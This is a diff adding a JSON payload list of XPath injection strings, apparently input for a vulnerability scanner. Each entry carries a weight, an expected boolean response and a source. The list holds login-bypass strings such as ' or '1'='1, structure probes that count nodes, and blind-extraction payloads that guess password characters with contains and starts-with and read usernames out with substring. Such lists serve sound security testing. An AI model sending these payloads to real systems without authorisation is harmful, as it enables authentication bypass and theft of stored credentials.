@@ -1,0 +1,118 @@
+[
+ {
+  "payload": "count(//*)",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "' or 1=1 or '",
+  "expect": "boolean",
+  "tags": [
+   "baseline"
+  ],
+  "weight": 9,
+  "source": "lowhunt"
+ },
+ {
+  "payload": "string(//user[name/text()='\" +vuln_var1+ \"' and password/text()='\" +vuln_var1+ \"']/account/text())",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' or '1'='1",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' or ''='",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "x' or 1=1 or 'x'='y",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "count(/child::node())",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "x' or name()='username' or 'x'='y",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' and count(/*)=1 and '1'='1",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' and count(/@*)=1 and '1'='1",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "' and count(/comment())=1 and '1'='1",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "')] | //user/*[contains(*,'",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "') and contains(../password,'c",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "') and starts-with(../password,'c",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "substring(//user[userid=5]/username,2,1)=CHAR_HERE",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ },
+ {
+  "payload": "substring(//user[userid=5]/username,2,1)=codepoints-to-string(INT_ORD_CHAR_HERE)",
+  "expect": "boolean",
+  "tags": [],
+  "weight": 5,
+  "source": "payloadsallthethings"
+ }
+]
